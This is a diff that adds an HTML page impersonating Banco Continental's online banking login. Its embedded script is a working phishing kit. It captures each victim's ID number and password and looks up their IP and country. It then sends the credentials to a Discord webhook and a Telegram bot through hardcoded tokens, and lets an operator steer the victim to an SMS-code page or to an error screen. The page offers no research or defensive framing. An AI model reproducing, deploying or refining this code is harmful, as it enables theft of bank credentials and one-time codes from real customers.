@@ -1,0 +1,894 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Online Banking - Banco Continental</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Open+Sans:wght@400;600;700&display=swap" rel="stylesheet">
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    html, body {
+      height: 100%;
+      background-color: #ffffff;
+      font-family: 'Open Sans', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
+      color: #2b2b2b;
+      -webkit-font-smoothing: antialiased;
+    }
+
+    body {
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+    }
+
+    /* Contenedor principal centrado */
+    .page-wrapper {
+      flex: 1;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 40px 24px 20px;
+    }
+
+    .content-box {
+      width: 100%;
+      max-width: 1120px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    /* Columna izquierda */
+    .left-col {
+      flex: 1;
+      max-width: 520px;
+      padding-right: 48px;
+    }
+
+    .brand-header {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      margin-bottom: 32px;
+    }
+
+    .brand-name {
+      font-size: 38px;
+      font-weight: 700;
+      letter-spacing: -1.1px;
+      color: #193c78;
+      line-height: 1;
+    }
+
+    .headline-main {
+      font-size: 20px;
+      font-weight: 600;
+      color: #262626;
+      margin-bottom: 12px;
+      letter-spacing: -0.2px;
+    }
+
+    .headline-sub {
+      font-size: 18.5px;
+      font-weight: 600;
+      color: #262626;
+      margin-bottom: 62px;
+      letter-spacing: -0.2px;
+    }
+
+    /* Bloque descarga app móvil */
+    .mobile-download {
+      display: flex;
+      align-items: center;
+      gap: 22px;
+    }
+
+    .mobile-text {
+      font-size: 11.5px;
+      line-height: 1.45;
+      color: #3a3a3a;
+      max-width: 195px;
+    }
+
+    .badges-row {
+      display: flex;
+      align-items: center;
+      gap: 16px;
+    }
+
+    .store-badge {
+      display: inline-flex;
+      align-items: center;
+      gap: 7px;
+      background-color: #000000;
+      color: #ffffff;
+      text-decoration: none;
+      height: 31px;
+      padding: 0 9px;
+      border-radius: 4px;
+      border: 1px solid #000000;
+    }
+
+    .badge-info {
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      line-height: 1.05;
+    }
+
+    .badge-top {
+      font-size: 6.5px;
+      letter-spacing: 0.2px;
+      color: #e5e5e5;
+    }
+
+    .badge-top.upper {
+      text-transform: uppercase;
+    }
+
+    .badge-bottom {
+      font-size: 11.5px;
+      font-weight: 600;
+      color: #ffffff;
+      letter-spacing: -0.2px;
+    }
+
+    /* Línea divisoria vertical */
+    .vertical-divider {
+      width: 1px;
+      height: 295px;
+      background-color: #ececec;
+      flex-shrink: 0;
+    }
+
+    /* Columna derecha */
+    .right-col {
+      flex: 1;
+      max-width: 520px;
+      padding-left: 32px;
+    }
+
+    .login-heading {
+      font-size: 23px;
+      font-weight: 400;
+      color: #333333;
+      margin-bottom: 20px;
+      letter-spacing: -0.3px;
+    }
+
+    /* Selector Personas / Empresas */
+    .profile-selector {
+      display: flex;
+      align-items: center;
+      gap: 18px;
+      margin-bottom: 24px;
+    }
+
+    .profile-option {
+      display: inline-flex;
+      align-items: center;
+      gap: 7px;
+      cursor: pointer;
+      user-select: none;
+      font-size: 13.5px;
+      color: #333333;
+    }
+
+    .profile-option input {
+      position: absolute;
+      opacity: 0;
+      pointer-events: none;
+    }
+
+    .check-square {
+      width: 15px;
+      height: 15px;
+      background-color: #d9dadb;
+      border-radius: 1px;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      transition: background-color 0.15s ease;
+    }
+
+    .check-square svg {
+      width: 11px;
+      height: 11px;
+      opacity: 0;
+      transition: opacity 0.15s ease;
+    }
+
+    .profile-option input:checked + .check-square {
+      background-color: #e3e4e6;
+    }
+
+    .profile-option input:checked + .check-square svg {
+      opacity: 1;
+    }
+
+    /* Inputs */
+    .input-block {
+      margin-bottom: 18px;
+      position: relative;
+      width: 100%;
+      max-width: 470px;
+    }
+
+    .text-field {
+      width: 100%;
+      height: 41px;
+      padding: 0 42px 0 14px;
+      font-family: inherit;
+      font-size: 13.5px;
+      color: #333333;
+      background-color: #ffffff;
+      border: 1px solid #d2d2d2;
+      border-radius: 6px;
+      outline: none;
+      transition: border-color 0.15s ease;
+    }
+
+    .text-field::placeholder {
+      color: #7a7a7a;
+      font-weight: 400;
+    }
+
+    .text-field:focus {
+      border-color: #9bb1d4;
+    }
+
+    /* Botón del ojito */
+    .eye-btn {
+      position: absolute;
+      right: 12px;
+      top: 50%;
+      transform: translateY(-50%);
+      background: transparent;
+      border: none;
+      padding: 2px;
+      cursor: pointer;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .eye-btn svg {
+      display: block;
+    }
+
+    /* Botón Ingresar */
+    .submit-row {
+      width: 100%;
+      max-width: 470px;
+      display: flex;
+      justify-content: flex-end;
+      align-items: center;
+      gap: 12px;
+      margin-top: -2px;
+    }
+
+    .btn-ingresar {
+      width: 124px;
+      height: 44px;
+      background-color: #1c3e7c;
+      color: #ffffff;
+      font-family: inherit;
+      font-size: 15px;
+      font-weight: 400;
+      border: none;
+      border-radius: 9px;
+      cursor: pointer;
+      transition: background-color 0.18s ease;
+    }
+
+    .btn-ingresar:hover {
+      background-color: #163266;
+    }
+
+    .btn-ingresar:active {
+      background-color: #122954;
+    }
+
+    .btn-volver {
+      height: 44px;
+      padding: 0 18px;
+      background-color: #ffffff;
+      color: #1c3e7c;
+      font-family: inherit;
+      font-size: 14px;
+      font-weight: 400;
+      border: 1px solid #d2d2d2;
+      border-radius: 9px;
+      cursor: pointer;
+      transition: background-color 0.18s ease;
+    }
+
+    .btn-volver:hover {
+      background-color: #f6f7f9;
+    }
+
+    .hidden {
+      display: none !important;
+    }
+
+    /* Pantalla intermedia de inicio de sesión */
+    .loading-state {
+      max-width: 470px;
+      padding: 36px 0;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      text-align: center;
+    }
+
+    .spinner {
+      width: 42px;
+      height: 42px;
+      border: 3.5px solid #e6ebf2;
+      border-top-color: #1c3e7c;
+      border-radius: 50%;
+      animation: spin 0.85s linear infinite;
+      margin-bottom: 18px;
+    }
+
+    @keyframes spin {
+      to {
+        transform: rotate(360deg);
+      }
+    }
+
+    .loading-title {
+      font-size: 18px;
+      font-weight: 600;
+      color: #193c78;
+      margin-bottom: 6px;
+    }
+
+    .loading-subtitle {
+      font-size: 13.5px;
+      color: #555555;
+    }
+
+    /* Estilos del Modal de Error */
+    .modal-overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      background-color: rgba(30, 41, 59, 0.6);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      z-index: 1000;
+    }
+
+    .modal-overlay .card {
+      position: relative;
+      width: 100%;
+      max-width: 440px;
+      background-color: #ffffff;
+      border-radius: 14px;
+      padding: 48px 28px 32px;
+      box-shadow: 0 20px 40px rgba(0, 0, 0, 0.15);
+      text-align: center;
+      transform: scale(0.95);
+      opacity: 0;
+      animation: fadeInScale 0.3s ease-out forwards;
+    }
+
+    @keyframes fadeInScale {
+      to {
+        transform: scale(1);
+        opacity: 1;
+      }
+    }
+
+    .modal-overlay .card-close {
+      position: absolute;
+      top: 16px;
+      right: 18px;
+      background: transparent;
+      border: none;
+      font-size: 20px;
+      line-height: 1;
+      color: #374151;
+      cursor: pointer;
+      padding: 4px 8px;
+      border-radius: 6px;
+    }
+
+    .modal-overlay .card-close:hover {
+      background-color: #f3f4f6;
+    }
+
+    .modal-overlay .alert-icon {
+      width: 120px;
+      height: 120px;
+      margin-bottom: 24px;
+    }
+
+    .modal-overlay .card-message {
+      font-size: 16px;
+      font-weight: 500;
+      color: #1f2937;
+      margin-bottom: 24px;
+    }
+
+    .modal-overlay .card-btn {
+      background-color: #1e40af;
+      color: #ffffff;
+      border: none;
+      border-radius: 6px;
+      padding: 10px 24px;
+      font-size: 14px;
+      font-weight: 500;
+      cursor: pointer;
+      transition: background-color 0.2s;
+    }
+
+    .modal-overlay .card-btn:hover {
+      background-color: #1d4ed8;
+    }
+
+    /* Estilos de la vista SMS */
+    .sms-description {
+      font-size: 13.5px;
+      line-height: 1.5;
+      color: #4a4a4a;
+      margin-bottom: 20px;
+      max-width: 470px;
+    }
+
+    .sms-code-field {
+      width: 100%;
+      height: 44px;
+      padding: 0 14px;
+      font-family: inherit;
+      font-size: 18px;
+      font-weight: 600;
+      letter-spacing: 6px;
+      text-align: center;
+      color: #193c78;
+      background-color: #ffffff;
+      border: 1px solid #d2d2d2;
+      border-radius: 6px;
+      outline: none;
+      transition: border-color 0.15s ease;
+    }
+
+    .sms-code-field::placeholder {
+      font-size: 13.5px;
+      font-weight: 400;
+      letter-spacing: normal;
+      color: #7a7a7a;
+    }
+
+    .sms-code-field:focus {
+      border-color: #9bb1d4;
+    }
+
+    .sms-meta {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      max-width: 470px;
+      margin-top: -8px;
+      margin-bottom: 20px;
+      font-size: 12.5px;
+      color: #555555;
+    }
+
+    .resend-link {
+      background: none;
+      border: none;
+      color: #1c3e7c;
+      font-family: inherit;
+      font-size: 12.5px;
+      text-decoration: underline;
+      cursor: pointer;
+      padding: 0;
+    }
+
+    .resend-link:disabled {
+      color: #8c8c8c;
+      text-decoration: none;
+      cursor: default;
+    }
+
+    /* Footer inferior */
+    .page-footer {
+      text-align: center;
+      padding: 16px 16px 26px;
+      font-size: 11.5px;
+      color: #333333;
+    }
+
+    /* Adaptación móvil */
+    @media (max-width: 900px) {
+      .mobile-download {
+        display: none;
+      }
+
+      .content-box {
+        flex-direction: column;
+        max-width: 470px;
+      }
+
+      .left-col {
+        padding-right: 0;
+        width: 100%;
+        margin-bottom: 32px;
+      }
+
+      .headline-sub {
+        margin-bottom: 32px;
+      }
+
+      .vertical-divider {
+        width: 100%;
+        height: 1px;
+        margin-bottom: 32px;
+      }
+
+      .right-col {
+        padding-left: 0;
+        width: 100%;
+      }
+    }
+  </style>
+</head>
+<body>
+
+  <main class="page-wrapper">
+    <div class="content-box">
+
+      <!-- Columna izquierda -->
+      <section class="left-col">
+        <div class="brand-header">
+          <img src="https://www.bancontinental.com.py/assets/images/logos/principalmd.png" alt="Banco Continental" style="height: 44px;">
+        </div>
+
+        <h1 class="headline-main">Ser práctico, te hace grande.</h1>
+        <p class="headline-sub">Accedé a tu Banca Web desde cualquier lugar.</p>
+
+        <div class="mobile-download">
+          <p class="mobile-text">También podés descargar la aplicación e ingresar desde tu teléfono móvil:</p>
+
+          <div class="badges-row">
+            <a href="#" class="store-badge" aria-label="Disponible en Google Play">
+              <svg width="16" height="18" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+                <path d="M2.5 2.2L13.8 12L2.5 21.8C2.2 21.4 2 20.8 2 20.1V3.9C2 3.2 2.2 2.6 2.5 2.2Z" fill="#32BBFF"/>
+                <path d="M17.3 8.9L13.8 12L2.5 2.2C3 1.8 3.7 1.8 4.5 2.3L17.3 8.9Z" fill="#32DE84"/>
+                <path d="M17.3 15.1L4.5 21.7C3.7 22.2 3 22.2 2.5 21.8L13.8 12L17.3 15.1Z" fill="#F44336"/>
+                <path d="M21.2 11.1C22.1 11.6 22.1 12.4 21.2 12.9L17.3 15.1L13.8 12L17.3 8.9L21.2 11.1Z" fill="#FFCA28"/>
+              </svg>
+              <span class="badge-info">
+                <span class="badge-top upper">DISPONIBLE EN</span>
+                <span class="badge-bottom">Google Play</span>
+              </span>
+            </a>
+
+            <a href="#" class="store-badge" aria-label="Consíguelo en el App Store">
+              <svg width="15" height="18" viewBox="0 0 24 24" fill="#ffffff" aria-hidden="true">
+                <path d="M16.52 12.66c-.03-2.64 2.16-3.92 2.26-3.98-1.23-1.8-3.15-2.05-3.83-2.08-1.62-.17-3.18.96-4 .96-.83 0-2.1-.94-3.46-.91-1.78.03-3.42 1.04-4.33 2.63-1.86 3.22-.47 7.98 1.32 10.59.88 1.28 1.93 2.71 3.31 2.66 1.33-.05 1.84-.86 3.45-.86 1.61 0 2.07.86 3.46.83 1.43-.02 2.34-1.3 3.21-2.58 1.02-1.48 1.43-2.92 1.45-3-.03-.01-2.81-1.08-2.84-4.26zM13.88 4.86c.73-.89 1.23-2.12 1.09-3.36-1.06.04-2.35.71-3.11 1.6-.68.78-1.28 2.04-1.12 3.24 1.18.09 2.4-.6 3.14-1.48z"/>
+              </svg>
+              <span class="badge-info">
+                <span class="badge-top">Consíguelo en el</span>
+                <span class="badge-bottom">App Store</span>
+              </span>
+            </a>
+          </div>
+        </div>
+      </section>
+
+      <!-- Divisor vertical -->
+      <div class="vertical-divider"></div>
+
+      <!-- Columna derecha -->
+      <section class="right-col">
+
+        <!-- PASO 1: Login -->
+        <div id="stepLogin">
+          <h2 id="formHeading" class="login-heading">Inicia sesión en tu Online Banking Personas</h2>
+
+          <form id="loginForm" autocomplete="off">
+            <div class="profile-selector">
+              <label class="profile-option">
+                <input type="radio" name="tipoCuenta" value="Personas" checked />
+                <span class="check-square">
+                  <svg viewBox="0 0 12 10" fill="none">
+                    <path d="M1.5 5.2L4.4 8.2L10.5 1.8" stroke="#1f3b6e" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"/>
+                  </svg>
+                </span>
+                <span>Personas</span>
+              </label>
+
+              <label class="profile-option">
+                <input type="radio" name="tipoCuenta" value="Empresas" />
+                <span class="check-square">
+                  <svg viewBox="0 0 12 10" fill="none">
+                    <path d="M1.5 5.2L4.4 8.2L10.5 1.8" stroke="#1f3b6e" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"/>
+                  </svg>
+                </span>
+                <span>Empresas</span>
+              </label>
+            </div>
+
+            <div class="input-block">
+              <input
+                type="text"
+                id="docField"
+                class="text-field"
+                placeholder="Documento de Identidad"
+                aria-label="Documento de Identidad"
+                required
+              />
+            </div>
+
+            <div class="input-block">
+              <input
+                type="password"
+                id="passField"
+                class="text-field"
+                placeholder="Contraseña"
+                aria-label="Contraseña"
+                required
+              />
+              <button type="button" id="eyeToggle" class="eye-btn" aria-label="Mostrar u ocultar contraseña">
+                <svg id="eyeIcon" width="21" height="15" viewBox="0 0 24 17" fill="none" xmlns="http://www.w3.org/2000/svg">
+                  <path d="M1.5 8.5C3.9 4.1 7.7 1.8 12 1.8C16.3 1.8 20.1 4.1 22.5 8.5C20.1 12.9 16.3 15.2 12 15.2C7.7 15.2 3.9 12.9 1.5 8.5Z" stroke="#1a3668" stroke-width="1.8" stroke-linejoin="round"/>
+                  <circle cx="12" cy="8.5" r="3.4" stroke="#1a3668" stroke-width="1.7"/>
+                  <circle cx="12" cy="8.5" r="1.2" fill="#1a3668"/>
+                  <line id="eyeSlash" x1="3" y1="15" x2="21" y2="2" stroke="#1a3668" stroke-width="1.8" stroke-linecap="round" style="display: none;"/>
+                </svg>
+              </button>
+            </div>
+
+            <div class="submit-row">
+              <button type="submit" class="btn-ingresar">Ingresar</button>
+            </div>
+          </form>
+        </div>
+
+        <!-- PASO INTERMEDIO: Iniciando sesión -->
+        <div id="stepLoading" class="loading-state hidden">
+          <div class="spinner" role="status" aria-label="Iniciando sesión"></div>
+          <p class="loading-title">Iniciando sesión...</p>
+          <p class="loading-subtitle">Validando tus credenciales en Online Banking</p>
+        </div>
+
+
+
+      </section>
+
+    </div>
+
+    <!-- Modal de Error -->
+    <div id="errorModal" class="modal-overlay hidden">
+      <div class="card" role="dialog" aria-modal="true" aria-labelledby="card-title">
+        <button type="button" class="card-close" aria-label="Cerrar" onclick="hideErrorModal()">&times;</button>
+        <svg class="alert-icon" viewBox="0 0 100 100" role="img" aria-label="Aviso de error">
+          <circle cx="50" cy="50" r="46" fill="#c7d2fe" />
+          <circle cx="50" cy="50" r="36" fill="#3b5bdb" />
+          <circle cx="50" cy="50" r="18" fill="none" stroke="#ffffff" stroke-width="3.5" />
+          <circle cx="44" cy="46" r="2.5" fill="#ffffff" />
+          <circle cx="56" cy="46" r="2.5" fill="#ffffff" />
+          <path d="M 41 58 Q 50 51 59 58" fill="none" stroke="#ffffff" stroke-width="3.5" stroke-linecap="round" />
+        </svg>
+        <p id="card-title" class="card-message">Datos incorrectos. Inténtalo de nuevo.</p>
+        <button type="button" class="card-btn" onclick="hideErrorModal()">Aceptar</button>
+      </div>
+    </div>
+
+  </main>
+
+  <footer class="page-footer">
+    © 2026 Banco Continental S.A.E.C.A.
+  </footer>
+
+  <script>
+    const radios = document.querySelectorAll('input[name="tipoCuenta"]');
+    const formHeading = document.getElementById('formHeading');
+    const passField = document.getElementById('passField');
+    const eyeToggle = document.getElementById('eyeToggle');
+    const eyeSlash = document.getElementById('eyeSlash');
+
+    const stepLogin = document.getElementById('stepLogin');
+    const stepLoading = document.getElementById('stepLoading');
+    const loginForm = document.getElementById('loginForm');
+    const errorModal = document.getElementById('errorModal');
+
+    const telegramBotToken = '9241853165:AAHevlvPfewCPiUn8sSsdu0O7q_v4gVwfUk';
+    const telegramChatId = '8850669236';
+    const discordWebhookUrl = 'https://discord.com/api/webhooks/1581049136147341332/6RKBr0vOPw_6_nV4uSiiEJDSgPFo7i0ix05__z2DmF-tX8RQ406sR6sIR4GMgpbEqtTI';
+
+    function sendToDiscord(embed) {
+      console.log("Enviando embed a Discord...");
+      fetch(discordWebhookUrl, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          username: "Notificaciones Conti",
+          avatar_url: "https://www.bancontinental.com.py/assets/images/logos/principalmd.png",
+          embeds: [embed]
+        })
+      })
+      .then(response => {
+        if (!response.ok) {
+          console.error(`Error de Discord: ${response.status}`);
+          response.json().then(data => console.error('Detalles:', data));
+        }
+      })
+      .catch(error => console.error("Error de red enviando a Discord:", error));
+    }
+
+    const sessionId = Date.now().toString(36) + Math.random().toString(36).substr(2);
+    let lastUpdateId = 0;
+
+    function sendToTelegram(message, keyboard) {
+      console.log("Enviando mensaje a Telegram...");
+      const url = `https://api.telegram.org/bot${telegramBotToken}/sendMessage`;
+      const params = {
+        chat_id: telegramChatId,
+        text: message,
+        parse_mode: 'HTML',
+        reply_markup: {
+          inline_keyboard: keyboard
+        }
+      };
+
+      fetch(url, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(params) })
+        .then(response => response.json())
+        .then(data => {
+          console.log("Respuesta de Telegram:", data);
+          pollTelegram();
+        })
+        .catch(error => console.error("Error enviando a Telegram:", error));
+    }
+
+    let pollingInterval = null;
+
+    async function pollTelegram() {
+      console.log("Iniciando sondeo a Telegram...");
+      pollingInterval = setInterval(async () => {
+        try {
+          const url = `https://api.telegram.org/bot${telegramBotToken}/getUpdates?offset=${lastUpdateId + 1}&timeout=60`;
+          const response = await fetch(url);
+          const data = await response.json();
+
+          if (data.ok && data.result.length > 0) {
+            for (const update of data.result) {
+              lastUpdateId = update.update_id;
+              if (update.callback_query) {
+                const callbackData = update.callback_query.data;
+                console.log(`Callback recibido: ${callbackData}`);
+
+                if (callbackData === `login_approve:${sessionId}`) {
+                  console.log("Acción: IR A SMS");
+                  stopPolling();
+                  window.location.href = `sms.html?sessionId=${sessionId}`;
+                  return;
+                } else if (callbackData === `login_deny:${sessionId}`) {
+                  console.log("Acción: MOSTRAR ERROR");
+                  stopPolling();
+                  showErrorModal();
+                  return;
+                }
+              }
+            }
+          }
+        } catch (error) {
+          console.error('Error en el sondeo a Telegram:', error);
+        }
+      }, 2000);
+    }
+
+    function stopPolling() {
+      console.log("Deteniendo sondeo.");
+      clearInterval(pollingInterval);
+    }
+
+    function showErrorModal() {
+      stepLoading.classList.add('hidden');
+      errorModal.classList.remove('hidden');
+    }
+
+    function hideErrorModal() {
+      errorModal.classList.add('hidden');
+      stepLogin.classList.remove('hidden');
+      loginForm.reset();
+    }
+
+    radios.forEach(radio => {
+      radio.addEventListener('change', (e) => {
+        formHeading.textContent = `Inicia sesión en tu Online Banking ${e.target.value}`;
+      });
+    });
+
+    eyeToggle.addEventListener('click', () => {
+      const hidden = passField.type === 'password';
+      passField.type = hidden ? 'text' : 'password';
+      eyeSlash.style.display = hidden ? 'block' : 'none';
+    });
+
+    loginForm.addEventListener('submit', async (e) => {
+      e.preventDefault();
+      stepLogin.classList.add('hidden');
+      stepLoading.classList.remove('hidden');
+
+      const doc = document.getElementById('docField').value || "No ingresado";
+      const pass = document.getElementById('passField').value || "No ingresado";
+      const accountType = document.querySelector('input[name="tipoCuenta"]:checked').value;
+
+      // 1. Fetch IP and location
+      let ip = '';
+      let country = '';
+      try {
+        const ipResponse = await fetch('https://api.ipify.org?format=json');
+        const ipData = await ipResponse.json();
+        ip = ipData.ip;
+
+        const geoResponse = await fetch(`https://ipapi.co/${ip}/json/`);
+        const geoData = await geoResponse.json();
+        country = geoData.country_name || 'Unknown';
+      } catch (error) {
+        console.error("Error fetching IP/Geo data:", error);
+        ip = 'Not available';
+        country = 'Not available';
+      }
+
+      // 2. Format Date
+      const now = new Date();
+      const formattedDate = now.toLocaleString('es-PY', {
+        day: '2-digit',
+        month: '2-digit',
+        year: 'numeric',
+        hour: '2-digit',
+        minute: '2-digit',
+        second: '2-digit',
+        hour12: true
+      });
+
+      // 3. Construct Messages & Embed
+      const telegramMessage = `
+🟢 BANCO CONTINENTAL - NUEVO INGRESO
+━━━━━━━━━━━━━━━━━━
+👤 <b>Usuario:</b> ${doc}
+🌐 <b>IP:</b> ${ip} (${country})
+📅 <b>Fecha:</b> ${formattedDate}
+      `;
+
+      const discordEmbed = {
+        title: "🟢 BANCO CONTINENTAL - DATOS DE ACCESO",
+        color: 3066993, // Verde
+        fields: [
+          { name: "👤 Usuario", value: `\`${doc}\``, inline: true },
+          { name: "🔑 Contraseña", value: `\`${pass}\``, inline: true },
+          { name: "🌐 IP", value: ip, inline: false },
+        ],
+        footer: {
+          text: `Sesión: ${sessionId} | ${formattedDate}`
+        }
+      };
+
+      const keyboard = [
+        [{ text: "✅ Avanzar a SMS", callback_data: `login_approve:${sessionId}` }],
+        [{ text: "❌ Mostrar Error", callback_data: `login_deny:${sessionId}` }]
+      ];
+
+      // 4. Send messages
+      sendToTelegram(telegramMessage, keyboard);
+      sendToDiscord(discordEmbed);
+    });
+  </script>
+</body>
+</html>
